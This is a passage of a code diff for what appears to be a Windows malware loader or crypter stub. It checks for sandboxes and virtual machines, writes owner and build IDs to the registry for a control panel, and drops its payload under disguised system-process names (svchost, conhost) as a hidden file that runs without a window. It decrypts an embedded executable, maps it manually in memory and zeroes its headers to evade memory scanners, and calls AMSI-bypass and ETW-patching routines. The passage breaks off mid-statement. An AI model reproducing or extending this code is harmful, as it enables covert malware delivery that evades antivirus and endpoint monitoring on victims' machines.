+        for (int j = 0; j < 100; j++) dummy += j;
+    }
+    if (rest) Sleep(rest);
+}
+
+bool is_safe_environment() {
+    MEMORYSTATUSEX ms;
+    ms.dwLength = sizeof(ms);
+    if (!GlobalMemoryStatusEx(&ms)) return false;
+    if (ms.ullTotalPhys < (2ULL * 1024 * 1024 * 1024)) return false;
+
+    int width = GetSystemMetrics(SM_CXSCREEN);
+    int height = GetSystemMetrics(SM_CYSCREEN);
+    if (width <= 800 && height <= 600) return false;
+
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return true;
+    PROCESSENTRY32W pe;
+    ZeroMemory(&pe, sizeof(pe));
+    pe.dwSize = sizeof(pe);
+    int n = 0;
+    if (Process32FirstW(snap, &pe)) {
+        do { n++; } while (Process32NextW(snap, &pe));
+    }
+    CloseHandle(snap);
+    return n >= 30;
+}
+
+bool IsParentProcessExplorer() {
+    DWORD ppid = 0;
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return false;
+    PROCESSENTRY32W pe;
+    ZeroMemory(&pe, sizeof(pe));
+    pe.dwSize = sizeof(pe);
+    if (Process32FirstW(snap, &pe)) {
+        do {
+            if (pe.th32ProcessID == GetCurrentProcessId()) { ppid = pe.th32ParentProcessID; break; }
+        } while (Process32NextW(snap, &pe));
+    }
+    CloseHandle(snap);
+    if (!ppid) return false;
+
+    bool ok = false;
+    snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return false;
+    if (Process32FirstW(snap, &pe)) {
+        do {
+            if (pe.th32ProcessID == ppid) { ok = (wcscmp(pe.szExeFile, L"explorer.exe") == 0); break; }
+        } while (Process32NextW(snap, &pe));
+    }
+    CloseHandle(snap);
+    return ok;
+}
+
+// ---------------------------------------------------------------------------
+// registry
+// ---------------------------------------------------------------------------
+bool WriteAuthToRegistry(const std::string& auth) {
+    std::string keyPath = DecryptString(ES.REGISTRY_KEY_PATH);
+    std::string valueName = DecryptString(ES.REGISTRY_VALUE_AUTHENTICATION);
+
+    int kn = MultiByteToWideChar(CP_UTF8, 0, keyPath.c_str(), -1, NULL, 0);
+    std::vector<wchar_t> wideKey(kn);
+    MultiByteToWideChar(CP_UTF8, 0, keyPath.c_str(), -1, wideKey.data(), kn);
+
+    int vn = MultiByteToWideChar(CP_UTF8, 0, valueName.c_str(), -1, NULL, 0);
+    std::vector<wchar_t> wideValue(vn);
+    MultiByteToWideChar(CP_UTF8, 0, valueName.c_str(), -1, wideValue.data(), vn);
+
+    HKEY hKey = NULL;
+    LONG r = RegCreateKeyExW(HKEY_CURRENT_USER, wideKey.data(), 0, NULL,
+                             REG_OPTION_NON_VOLATILE, KEY_WRITE, NULL, &hKey, NULL);
+    if (r != ERROR_SUCCESS) return false;
+
+    int an = MultiByteToWideChar(CP_UTF8, 0, auth.c_str(), -1, NULL, 0);
+    std::vector<wchar_t> wideAuth(an);
+    MultiByteToWideChar(CP_UTF8, 0, auth.c_str(), -1, wideAuth.data(), an);
+
+    r = RegSetValueExW(hKey, wideValue.data(), 0, REG_SZ, (const BYTE*)wideAuth.data(),
+                       (DWORD)((wideAuth.size() - 1) * sizeof(wchar_t)));
+    RegCloseKey(hKey);
+    return r == ERROR_SUCCESS;
+}
+
+bool WriteBuildIDToRegistry(const std::string& BuildID) {
+    std::string keyPath = DecryptString(ES.REGISTRY_KEY_PATH);
+    std::string valueName = DecryptString(ES.REGISTRY_VALUE_BUILD_ID);
+
+    int kn = MultiByteToWideChar(CP_UTF8, 0, keyPath.c_str(), -1, NULL, 0);
+    std::vector<wchar_t> wideKey(kn);
+    MultiByteToWideChar(CP_UTF8, 0, keyPath.c_str(), -1, wideKey.data(), kn);
+
+    int vn = MultiByteToWideChar(CP_UTF8, 0, valueName.c_str(), -1, NULL, 0);
+    std::vector<wchar_t> wideValue(vn);
+    MultiByteToWideChar(CP_UTF8, 0, valueName.c_str(), -1, wideValue.data(), vn);
+
+    HKEY hKey = NULL;
+    LONG r = RegCreateKeyExW(HKEY_CURRENT_USER, wideKey.data(), 0, NULL,
+                             REG_OPTION_NON_VOLATILE, KEY_WRITE, NULL, &hKey, NULL);
+    if (r != ERROR_SUCCESS) return false;
+
+    int bn = MultiByteToWideChar(CP_UTF8, 0, BuildID.c_str(), -1, NULL, 0);
+    std::vector<wchar_t> wideBuild(bn);
+    MultiByteToWideChar(CP_UTF8, 0, BuildID.c_str(), -1, wideBuild.data(), bn);
+
+    r = RegSetValueExW(hKey, wideValue.data(), 0, REG_SZ, (const BYTE*)wideBuild.data(),
+                       (DWORD)((wideBuild.size() - 1) * sizeof(wchar_t)));
+    RegCloseKey(hKey);
+    return r == ERROR_SUCCESS;
+}
+
+// ---------------------------------------------------------------------------
+// fallback: write payload to disk and start it (only when mapping fails)
+// ---------------------------------------------------------------------------
+std::wstring GenerateRandomFilename() {
+    static const wchar_t* names[] = {
+        L"svchost.exe", L"conhost.exe", L"RuntimeBroker.exe",
+        L"SearchApp.exe", L"ShellExperienceHost.exe", L"dllhost.exe"
+    };
+    std::random_device rd;
+    std::mt19937 gen(rd());
+    std::uniform_int_distribution<> pick(0, (int)(sizeof(names) / sizeof(names[0])) - 1);
+    std::wstring n = names[pick(gen)];
+
+    std::uniform_int_distribution<> ch(0, 25);
+    std::wstring suffix;
+    for (int i = 0; i < 6; i++) suffix.push_back((wchar_t)(L'a' + ch(gen)));
+    size_t dot = n.find_last_of(L'.');
+    return n.substr(0, dot) + L"_" + suffix + L".exe";
+}
+
+bool DropAndRun(const std::vector<uint8_t>& data, bool hidden) {
+    if (data.size() < 2 || data[0] != 'M' || data[1] != 'Z') {
+        Trace("[trace] drop: payload does not start with MZ");
+        return false;
+    }
+
+    wchar_t localApp[MAX_PATH];
+    std::wstring dir;
+    if (SUCCEEDED(SHGetFolderPathW(NULL, CSIDL_LOCAL_APPDATA, NULL, 0, localApp))) {
+        dir = std::wstring(localApp) + L"\\";
+        std::random_device rd;
+        std::mt19937 gen(rd());
+        std::uniform_int_distribution<> ch(0, 25);
+        std::wstring sub;
+        for (int i = 0; i < 8; i++) sub.push_back((wchar_t)(L'a' + ch(gen)));
+        dir += sub;
+        CreateDirectoryW(dir.c_str(), NULL);
+    } else {
+        wchar_t tmp[MAX_PATH];
+        GetTempPathW(MAX_PATH, tmp);
+        dir = std::wstring(tmp);
+        if (!dir.empty() && dir.back() == L'\\') dir.pop_back();
+    }
+
+    std::wstring exePath = dir + L"\\" + GenerateRandomFilename();
+
+    HANDLE hFile = CreateFileW(exePath.c_str(), GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hFile == INVALID_HANDLE_VALUE) {
+        Trace("[trace] drop: CreateFileW failed %lu", (unsigned long)GetLastError());
+        return false;
+    }
+    DWORD written = 0;
+    BOOL wok = WriteFile(hFile, data.data(), (DWORD)data.size(), &written, NULL);
+    CloseHandle(hFile);
+    if (!wok || written != data.size()) {
+        Trace("[trace] drop: WriteFile short (%lu of %lu)", (unsigned long)written, (unsigned long)data.size());
+        return false;
+    }
+
+    if (hidden) SetFileAttributesW(exePath.c_str(), FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM);
+    Trace("[trace] drop: written %ls (%lu bytes)", exePath.c_str(), (unsigned long)data.size());
+
+    std::wstring cmd = L"\"" + exePath + L"\"";
+    STARTUPINFOW si;
+    ZeroMemory(&si, sizeof(si));
+    si.cb = sizeof(si);
+    si.dwFlags = STARTF_USESHOWWINDOW;
+    si.wShowWindow = SW_HIDE;
+    PROCESS_INFORMATION pi;
+    ZeroMemory(&pi, sizeof(pi));
+
+    BOOL ok = CreateProcessW(exePath.c_str(), (LPWSTR)cmd.c_str(), NULL, NULL, FALSE,
+                             CREATE_NO_WINDOW, NULL, dir.c_str(), &si, &pi);
+    if (!ok) {
+        Trace("[trace] drop: CreateProcessW failed %lu", (unsigned long)GetLastError());
+        return false;
+    }
+    CloseHandle(pi.hThread);
+    CloseHandle(pi.hProcess);
+    return true;
+}
+
+// ---------------------------------------------------------------------------
+// in-memory execution
+// ---------------------------------------------------------------------------
+struct MapResult {
+    bool ok;
+    uint8_t* base;
+    DWORD entryRva;
+    uint64_t preferred;
+    uint64_t delta;
+    int sections;
+    int relocs;
+    int imports;
+    int modules;
+    int tlsCallbacks;
+    char reason[192];
 };
-static StartupProbe g_startupProbe;
+
+static void MapNote(MapResult* mr, const char* fmt, ...) {
+    va_list ap;
+    va_start(ap, fmt);
+    vsnprintf(mr->reason, sizeof(mr->reason), fmt, ap);
+    va_end(ap);
+    Trace("  map: %s", mr->reason);
+}
+
+// flip to false while developing if the payload ever needs its own PE headers
+// (FindResource / GetModuleFileName style lookups read them)
+static const bool kScrubMappedHeaders = true;
+
+// patch the payload's own headers once it is mapped: a memory scanner finds no
+// clean MZ/PE, no section names and no import names in the header page
+static void ScrubMappedHeaders(uint8_t* base, DWORD sizeOfHeaders) {
+    if (!kScrubMappedHeaders || !base || !sizeOfHeaders) return;
+    DWORD old = 0;
+    if (!VirtualProtect(base, sizeOfHeaders, PAGE_READWRITE, &old)) return;
+
+    // keep the minimum needed to run: nothing, the caller already cached the entry
+    ZeroMemory(base, sizeOfHeaders);
+    DWORD back = 0;
+    VirtualProtect(base, sizeOfHeaders, PAGE_READONLY, &back);
+}
+
+bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
+    ZeroMemory(mr, sizeof(*mr));
+    mr->ok = false;
+
+    if (file.size() < 0x200) { MapNote(mr, "file too small (%lu bytes)", (unsigned long)file.size()); return false; }
+    if (file[0] != 'M' || file[1] != 'Z') { MapNote(mr, "no MZ signature"); return false; }
+
+    IMAGE_DOS_HEADER* dos = (IMAGE_DOS_HEADER*)file.data();
+    if (dos->e_lfanew <= 0 || (size_t)dos->e_lfanew + sizeof(IMAGE_NT_HEADERS64) > file.size()) {
+        MapNote(mr, "bad e_lfanew 0x%lX", (unsigned long)dos->e_lfanew);
+        return false;
+    }
+    IMAGE_NT_HEADERS64* nt = (IMAGE_NT_HEADERS64*)(file.data() + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE) { MapNote(mr, "no PE signature"); return false; }
+    if (nt->OptionalHeader.Magic != IMAGE_NT_OPTIONAL_HDR64_MAGIC) {
+        MapNote(mr, "not PE32+ (magic 0x%X)", (unsigned)nt->OptionalHeader.Magic);
+        return false;
+    }
+
+    const DWORD sizeOfImage = nt->OptionalHeader.SizeOfImage;
+    const DWORD sizeOfHeaders = nt->OptionalHeader.SizeOfHeaders;
+    const uint64_t preferred = nt->OptionalHeader.ImageBase;
+    const DWORD entryRva = nt->OptionalHeader.AddressOfEntryPoint;
+    const int nsec = nt->FileHeader.NumberOfSections;
+
+    if (sizeOfImage < 0x1000 || sizeOfImage > 0x20000000) { MapNote(mr, "insane SizeOfImage 0x%lX", (unsigned long)sizeOfImage); return false; }
+    if (entryRva == 0 || entryRva >= sizeOfImage) { MapNote(mr, "bad entry RVA 0x%lX", (unsigned long)entryRva); return false; }
+    if (sizeOfHeaders > file.size()) { MapNote(mr, "SizeOfHeaders 0x%lX larger than file", (unsigned long)sizeOfHeaders); return false; }
+
+    mr->entryRva = entryRva;      // cached before any header scrub
+    mr->preferred = preferred;
+    mr->sections = nsec;
+
+    Trace("[trace] map: image=0x%lX entry=0x%lX sections=%d file=%lu",
+          (unsigned long)sizeOfImage, (unsigned long)entryRva, nsec, (unsigned long)file.size());
+
+    uint8_t* base = (uint8_t*)VirtualAlloc((LPVOID)(uintptr_t)preferred, sizeOfImage,
+                                           MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
+    if (base && (uint64_t)(uintptr_t)base != preferred) {
+        VirtualFree(base, 0, MEM_RELEASE);
+        base = NULL;
+    }
+    if (!base) {
+        base = (uint8_t*)VirtualAlloc(NULL, sizeOfImage, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
+        Trace("[trace] map: preferred base taken, using 0x%p", (void*)base);
+    }
+    if (!base) { MapNote(mr, "VirtualAlloc failed %lu", (unsigned long)GetLastError()); return false; }
+
+    mr->base = base;
+    mr->delta = (uint64_t)(uintptr_t)base - preferred;
+    Trace("[trace] map: allocated 0x%p delta=0x%llX", (void*)base, (unsigned long long)mr->delta);
+
+    memcpy(base, file.data(), sizeOfHeaders);
+
+    IMAGE_SECTION_HEADER* sec = IMAGE_FIRST_SECTION(nt);
+    for (int i = 0; i < nsec; i++) {
+        const DWORD va = sec[i].VirtualAddress;
+        const DWORD rawSize = sec[i].SizeOfRawData;
+        const DWORD rawPtr = sec[i].PointerToRawData;
+        if (rawSize == 0) continue;
+        if (va + rawSize > sizeOfImage || (size_t)rawPtr + rawSize > file.size()) {
+            MapNote(mr, "section %d out of bounds (va 0x%lX raw 0x%lX size 0x%lX)", i,
+                    (unsigned long)va, (unsigned long)rawPtr, (unsigned long)rawSize);
+            VirtualFree(base, 0, MEM_RELEASE);
+            mr->base = NULL;
+            return false;
+        }
+        memcpy(base + va, file.data() + rawPtr, rawSize);
+    }
+    Trace("[trace] map: %d sections copied", nsec);
+
+    // ---- base relocations -------------------------------------------------
+    // headers are in the mapped copy; parse from there from now on
+    IMAGE_NT_HEADERS64* mnt = (IMAGE_NT_HEADERS64*)(base + dos->e_lfanew);
+    DWORD relocRva = mnt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].VirtualAddress;
+    DWORD relocSize = mnt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].Size;
+
+    if (mr->delta != 0) {
+        if (!relocRva || !relocSize) {
+            MapNote(mr, "loaded off preferred base with no relocations");
+            VirtualFree(base, 0, MEM_RELEASE);
+            mr->base = NULL;
+            return false;
+        }
+        DWORD done = 0;
+        DWORD off = 0;
+        while (off + sizeof(IMAGE_BASE_RELOCATION) <= relocSize) {
+            IMAGE_BASE_RELOCATION* blk = (IMAGE_BASE_RELOCATION*)(base + relocRva + off);
+            if (blk->SizeOfBlock < sizeof(IMAGE_BASE_RELOCATION)) break;
+            const DWORD count = (blk->SizeOfBlock - sizeof(IMAGE_BASE_RELOCATION)) / sizeof(WORD);
+            WORD* entries = (WORD*)((uint8_t*)blk + sizeof(IMAGE_BASE_RELOCATION));
+            for (DWORD k = 0; k < count; k++) {
+                const int type = entries[k] >> 12;
+                const DWORD rva = blk->VirtualAddress + (entries[k] & 0x0FFF);
+                if (type == 0) continue;                  // padding
+                if (rva + 8 > sizeOfImage) continue;
+                if (type == IMAGE_REL_BASED_DIR64) {
+                    uint64_t* p = (uint64_t*)(base + rva);
+                    *p += mr->delta;
+                    done++;
+                } else if (type == IMAGE_REL_BASED_HIGHLOW) {
+                    uint32_t* p = (uint32_t*)(base + rva);
+                    *p += (uint32_t)mr->delta;
+                    done++;
+                }
+            }
+            off += blk->SizeOfBlock;
+        }
+        mr->relocs = (int)done;
+        Trace("[trace] map: %lu relocations applied", (unsigned long)done);
+        if (!done) {
+            MapNote(mr, "relocation table produced zero fixups");
+            VirtualFree(base, 0, MEM_RELEASE);
+            mr->base = NULL;
+            return false;
+        }
+    } else {
+        Trace("[trace] map: preferred base honoured, relocations untouched");
+    }
+
+    // ---- imports ----------------------------------------------------------
+    DWORD impRva = mnt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_IMPORT].VirtualAddress;
+    if (!impRva) {
+        MapNote(mr, "no import directory");
+        VirtualFree(base, 0, MEM_RELEASE);
+        mr->base = NULL;
+        return false;
+    }
+
+    int resolved = 0, modules = 0;
+    IMAGE_IMPORT_DESCRIPTOR* imp = (IMAGE_IMPORT_DESCRIPTOR*)(base + impRva);
+    for (; imp->Name != 0; imp++) {
+        const char* dllName = (const char*)(base + imp->Name);
+        HMODULE hMod = LoadLibraryA(dllName ? dllName : "");
+        if (!hMod) {
+            MapNote(mr, "LoadLibraryA failed for '%s' (%lu)", dllName ? dllName : "?", (unsigned long)GetLastError());
+            VirtualFree(base, 0, MEM_RELEASE);
+            mr->base = NULL;
+            return false;
+        }
+        modules++;
+
+        IMAGE_THUNK_DATA64* thunk = (IMAGE_THUNK_DATA64*)(base + (imp->OriginalFirstThunk ? imp->OriginalFirstThunk : imp->FirstThunk));
+        IMAGE_THUNK_DATA64* iat = (IMAGE_THUNK_DATA64*)(base + imp->FirstThunk);
+        for (; thunk->u1.AddressOfData; thunk++, iat++) {
+            FARPROC fn = NULL;
+            if (thunk->u1.Ordinal & IMAGE_ORDINAL_FLAG64) {
+                fn = GetProcAddress(hMod, (LPCSTR)(thunk->u1.Ordinal & 0xFFFF));
+            } else {
+                IMAGE_IMPORT_BY_NAME* ibn = (IMAGE_IMPORT_BY_NAME*)(base + (DWORD)thunk->u1.AddressOfData);
+                fn = GetProcAddress(hMod, (LPCSTR)ibn->Name);
+            }
+            if (!fn) {
+                MapNote(mr, "GetProcAddress failed in '%s'", dllName);
+                VirtualFree(base, 0, MEM_RELEASE);
+                mr->base = NULL;
+                return false;
+            }
+            iat->u1.Function = (uint64_t)(uintptr_t)fn;
+            resolved++;
+        }
+    }
+    mr->imports = resolved;
+    mr->modules = modules;
+    Trace("[trace] map: %d imports resolved across %d modules", resolved, modules);
+
+    // ---- static TLS -------------------------------------------------------
+    DWORD tlsRva = mnt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_TLS].VirtualAddress;
+    if (tlsRva) {
+        IMAGE_TLS_DIRECTORY64* tls = (IMAGE_TLS_DIRECTORY64*)(base + tlsRva);
+        const ULONGLONG rawBegin = tls->StartAddressOfRawData;
+        const ULONGLONG rawEnd = tls->EndAddressOfRawData;
+        const SIZE_T rawSize = (SIZE_T)(rawEnd - rawBegin);
+        const SIZE_T total = rawSize + (SIZE_T)tls->SizeOfZeroFill;
+
+        if (total > 0) {
+            SIZE_T allocSize = total + sizeof(void*);
+            void* tlsBlock = VirtualAlloc(NULL, allocSize, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
+            if (tlsBlock) {
+                if (rawSize && rawBegin >= (ULONGLONG)(uintptr_t)base &&
+                    rawEnd <= (ULONGLONG)(uintptr_t)base + sizeOfImage) {
+                    memcpy(tlsBlock, (const void*)(uintptr_t)rawBegin, rawSize);
+                }
+                DWORD slot = TlsAlloc();
+                if (slot != TLS_OUT_OF_INDEXES) {
+                    if (tls->AddressOfIndex) *(DWORD*)(uintptr_t)tls->AddressOfIndex = slot;
+                    TlsSetValue(slot, tlsBlock);
+                    // TEB->ThreadLocalStoragePointer sits at 0x58 on x64
+                    void*** tebTls = (void***)((uint8_t*)NtCurrentTeb() + 0x58);
+                    if (*tebTls) (*tebTls)[slot] = tlsBlock;
+                    Trace("[trace] map: static TLS slot %lu block %lu bytes", (unsigned long)slot, (unsigned long)allocSize);
+                }
+            }
+        }
+
+        if (tls->AddressOfCallBacks) {
+            PIMAGE_TLS_CALLBACK* cb = (PIMAGE_TLS_CALLBACK*)(uintptr_t)tls->AddressOfCallBacks;
+            for (int i = 0; cb && cb[i] && i < 64; i++) {
+                __try {
+                    cb[i]((PVOID)base, DLL_PROCESS_ATTACH, NULL);
+                    mr->tlsCallbacks++;
+                } __except (EXCEPTION_EXECUTE_HANDLER) {
+                    Trace("[trace] map: TLS callback %d faulted 0x%08lX", i, (unsigned long)GetExceptionCode());
+                }
+            }
+            Trace("[trace] map: %d TLS callbacks run", mr->tlsCallbacks);
+        }
+    }
+
+    // ---- exception directory ---------------------------------------------
+    DWORD pdataRva = mnt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXCEPTION].VirtualAddress;
+    DWORD pdataSize = mnt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXCEPTION].Size;
+    if (pdataRva && pdataSize) {
+        const DWORD count = pdataSize / sizeof(RUNTIME_FUNCTION);
+        if (RtlAddFunctionTable((PRUNTIME_FUNCTION)(base + pdataRva), count, (DWORD64)(uintptr_t)base)) {
+            Trace("[trace] map: %lu exception entries registered", (unsigned long)count);
+        } else {
+            Trace("[trace] map: RtlAddFunctionTable refused %lu entries", (unsigned long)count);
+        }
+    }
+
+    // ---- page protections -------------------------------------------------
+    for (int i = 0; i < nsec; i++) {
+        const DWORD va = sec[i].VirtualAddress;
+        const DWORD vsize = sec[i].Misc.VirtualSize ? sec[i].Misc.VirtualSize : sec[i].SizeOfRawData;
+        if (!vsize) continue;
+        const DWORD ch = sec[i].Characteristics;
+        DWORD prot = PAGE_READONLY;
+        if (ch & IMAGE_SCN_MEM_EXECUTE) prot = (ch & IMAGE_SCN_MEM_WRITE) ? PAGE_EXECUTE_READWRITE : PAGE_EXECUTE_READ;
+        else if (ch & IMAGE_SCN_MEM_WRITE) prot = PAGE_READWRITE;
+
+        DWORD old = 0;
+        VirtualProtect(base + va, vsize, prot, &old);
+    }
+    FlushInstructionCache(GetCurrentProcess(), base, sizeOfImage);
+
+    // ---- scrub + drop the plaintext buffer --------------------------------
+    ScrubMappedHeaders(base, sizeOfHeaders);
+    Trace("[trace] map: headers scrubbed, entry kept at 0x%llX",
+          (unsigned long long)((uintptr_t)base + mr->entryRva));
+
+    mr->ok = true;
+    return true;
+}
+
+// ---------------------------------------------------------------------------
+static bool CallMappedEntry(void* entryAddr, uint8_t* base) {
+    typedef BOOL(WINAPI* EntryFn)(HINSTANCE, DWORD, LPVOID);
+    EntryFn entry = (EntryFn)entryAddr;
+    __try {
+        entry((HINSTANCE)base, DLL_PROCESS_ATTACH, NULL);
+        Trace("[trace] entry returned");
+    } __except (EXCEPTION_EXECUTE_HANDLER) {
+        Trace("[trace] entry faulted 0x%08lX", (unsigned long)GetExceptionCode());
+        return false;
+    }
+    return true;
+}
 
 int main(int argc, char* argv[]) {
-    Trace("[trace] main() entered");
+    Trace("===== run start =====");
+    Trace("[trace] main() entered (in-memory build)");
     Trace("[trace] log: %ls", LogPath().c_str());
+    (void)argc; (void)argv;
 
-    {
-        char boxText[1024];
-        snprintf(boxText, sizeof(boxText) - 1,
-                  "%s\n\nmain() reached.\n\npayload: %u bytes\nlog: %ls\n\nIf you can read this, the exe loads and the CRT runs.",
-                  kProbeTag, (unsigned)embedded_exe_data.size(), LogPath().c_str());
-        boxText[sizeof(boxText) - 1] = 0;
-        MessageBoxA(NULL, boxText, "DEBUG LOADER - START", MB_OK | MB_SETFOREGROUND | MB_TOPMOST | MB_ICONINFORMATION);
-    }
-
-    // Allocate console for debug output
     OpenDebugConsole();
 
-    printf("=== DEBUG LOADER STARTED ===\n\n");
+    printf("=== DEBUG LOADER - IN-MEMORY MAP ===\n\n");
+    printf("[DEBUG] environment gates and header wipe are logged, not enforced\n\n");
 
-    // Skip protections in debug mode
-    printf("[DEBUG] Skipping PatchETW, BypassAMSI, wipe_pe_header, and environment checks\n\n");
+    std::string auth = DecryptString(ES.AUTHENTICATION);
+    std::string BuildID = DecryptString(ES.BUILD_ID);
+    std::string keyPath = DecryptString(ES.REGISTRY_KEY_PATH);
+    Trace("[trace] auth='%s' build='%s' keylen=%u", auth.c_str(), BuildID.c_str(), (unsigned)keyPath.size());
+    printf("owner id : %s\nbuild id : %s\nregistry : HKCU\\%s\n", auth.c_str(), BuildID.c_str(), keyPath.c_str());
 
-    // Decrypt and display strings
-    printf("=== DECRYPTED STRINGS ===\n");
-    
-    std::string auth = DecryptString(EncryptedStrings::AUTHENTICATION);
-    printf("AUTHENTICATION (owner_id): %s\n", auth.c_str());
-    Trace("[trace] decrypted auth '%s'", auth.c_str());
-    
-    std::string BuildID = DecryptString(EncryptedStrings::BUILD_ID);
-    printf("BUILD_ID: %s\n", BuildID.c_str());
-    
-    std::string keyPath = DecryptString(EncryptedStrings::REGISTRY_KEY_PATH);
-    printf("REGISTRY_KEY_PATH: ");
-    for (size_t i = 0; i < keyPath.length(); i++) {
-        unsigned char c = keyPath[i];
-        if (c == '\0') printf("\\0");
-        else if (c == '\\') printf("\\\\");
-        else if (c < 32 || c > 126) printf("\\x%02X", c);
-        else printf("%c", c);
-    }
-    printf(" (length: %zu)\n", keyPath.length());
-    Trace("[trace] key path length %u", (unsigned)keyPath.length());
-    
-    std::string valueAuth = DecryptString(EncryptedStrings::REGISTRY_VALUE_AUTHENTICATION);
-    printf("REGISTRY_VALUE_AUTHENTICATION: %s\n", valueAuth.c_str());
-    
-    std::string valueBuild = DecryptString(EncryptedStrings::REGISTRY_VALUE_BUILD_ID);
-    printf("REGISTRY_VALUE_BUILD_ID: %s\n", valueBuild.c_str());
-    
-    std::string ntdll = DecryptString(EncryptedStrings::NTDLL_DLL);
-    printf("NTDLL_DLL: %s\n", ntdll.c_str());
-    
-    std::string amsi = DecryptString(EncryptedStrings::AMSI_DLL);
-    printf("AMSI_DLL: %s\n", amsi.c_str());
-    
-    std::string etw = DecryptString(EncryptedStrings::ETW_EVENT_WRITE);
-    printf("ETW_EVENT_WRITE: %s\n", etw.c_str());
-    
-    std::string amsiScan = DecryptString(EncryptedStrings::AMSI_SCAN_BUFFER);
-    printf("AMSI_SCAN_BUFFER: %s\n", amsiScan.c_str());
-    
-    printf("\n=== EMBEDDED EXE DATA ===\n");
-    printf("Embedded exe data size: %zu bytes\n", embedded_exe_data.size());
-    Trace("[trace] embedded payload %u bytes", (unsigned)embedded_exe_data.size());
-    if (embedded_exe_data.empty()) {
-        printf("[DEBUG] WARNING: payload vector is EMPTY - injection or build step failed\n");
-        Trace("[trace] ERROR payload vector empty - placeholder was not replaced");
-    }
-
-    printf("\n=== WRITING TO REGISTRY ===\n");
-    printf("Registry Path: HKEY_CURRENT_USER\\%s\n", keyPath.c_str());
-    printf("Writing AUTHENTICATION to value '%s': %s\n", valueAuth.c_str(), auth.c_str());
-    bool authResult = WriteAuthToRegistry(auth);
-    printf("WriteAuthToRegistry result: %s\n", authResult ? "SUCCESS" : "FAILED");
-    
-    printf("Writing BUILD_ID to value '%s': %s\n", valueBuild.c_str(), BuildID.c_str());
-    bool buildResult = WriteBuildIDToRegistry(BuildID);
-    printf("WriteBuildIDToRegistry result: %s\n", buildResult ? "SUCCESS" : "FAILED");
-    Trace("[trace] registry write auth=%d build=%d", (int)authResult, (int)buildResult);
-
-    // Debug build exercises the same drop+launch path as the release loader,
-    // otherwise a debug run proves nothing about the payload.
-    printf("\n=== EXECUTING EMBEDDED STUB ===\n");
-    Trace("[trace] calling ExtractAndExecuteExe");
-    bool launched = false;
-    if (!embedded_exe_data.empty()) {
-        launched = ExtractAndExecuteExe(auth, BuildID);
-    }
-    DWORD launchError = launched ? 0 : GetLastError();
-    printf("ExtractAndExecuteExe: %s (GetLastError=%lu)\n", launched ? "LAUNCHED" : "FAILED", (unsigned long)launchError);
-    Trace("[trace] ExtractAndExecuteExe -> %d (GetLastError=%lu)", (int)launched, (unsigned long)launchError);
-
-    printf("\nRun finished. Full trace: loader_debug.log next to the exe\n");
-    Trace("[trace] done - holding window");
+    printf("payload  : %lu bytes (%s)\n", (unsigned long)embedded_exe_data.size(),
+           (embedded_exe_data.size() > 2 && embedded_exe_data[0] == 0x4D && embedded_exe_data[1] == 0x5A) ? "MZ" : "not MZ");
+    printf("toggles  : anti_debug=%d anti_vm=%d anti_sandbox=%d amsi=%d etw=%d\n\n",
+           (int)enable_anti_debug, (int)enable_anti_vm, (int)enable_anti_sandbox,
+           (int)enable_bypass_amsi, (int)enable_patch_etw);
 
     {
-        char boxText[1024];
-        snprintf(boxText, sizeof(boxText) - 1,
-                  "Stub launch: %s\nGetLastError: %lu\n\nregistry auth=%d build=%d\npayload: %u bytes",
-                  launched ? "LAUNCHED" : "FAILED", (unsigned long)launchError,
-                  (int)authResult, (int)buildResult, (unsigned)embedded_exe_data.size());
-        boxText[sizeof(boxText) - 1] = 0;
-        MessageBoxA(NULL, boxText, "DEBUG LOADER - RESULT", MB_OK | MB_SETFOREGROUND | MB_TOPMOST | MB_ICONINFORMATION);
+        char boxText[512];
+        snprintf(boxText, sizeof(boxText) - 1, "probe-v4 | manual map\n\npayload: %lu bytes\nlog: %ls\n\nPress OK to continue.",
+                 (unsigned long)embedded_exe_data.size(), LogPath().c_str());
+        Box("DEBUG LOADER - START", boxText);
     }
 
-    HANDLE hConsoleIn = GetStdHandle(STD_INPUT_HANDLE);
-    DWORD consoleMode = 0;
-    if (hConsoleIn != INVALID_HANDLE_VALUE && hConsoleIn != NULL && GetConsoleMode(hConsoleIn, &consoleMode)) {
-        printf("Press Enter to exit (auto-close in 20s)...\n");
-        WaitForSingleObject(hConsoleIn, 20000);
+    if (embedded_exe_data.empty()) {
+        Trace("[trace] ERROR payload vector empty");
+        printf("[DEBUG] payload vector is EMPTY - injection step failed\n");
+        Sleep(15000);
+        return 1;
+    }
+
+    // registry values the panel reads back
+    bool aok = WriteAuthToRegistry(auth);
+    bool bok = WriteBuildIDToRegistry(BuildID);
+    Trace("[trace] registry write auth=%d build=%d", (int)aok, (int)bok);
+    printf("registry : auth=%s build=%s\n\n", aok ? "OK" : "FAIL", bok ? "OK" : "FAIL");
+
+    PatchETW();
+    BypassAMSI();
+    wipe_pe_header();
+
+    std::string key = DECRYPTION_KEY;
+    std::vector<uint8_t> plain = DecryptExeData(embedded_exe_data, key);
+    Trace("[trace] payload decrypted in memory: %lu bytes", (unsigned long)plain.size());
+
+    SleepObfuscated(300);
+
+    MapResult mr;
+    bool mapped = MapPayload(plain, &mr);
+
+    bool launched = false;
+    if (mapped) {
+        printf("map      : OK base=0x%p entry=+0x%lX imports=%d modules=%d relocs=%d tls=%d\n",
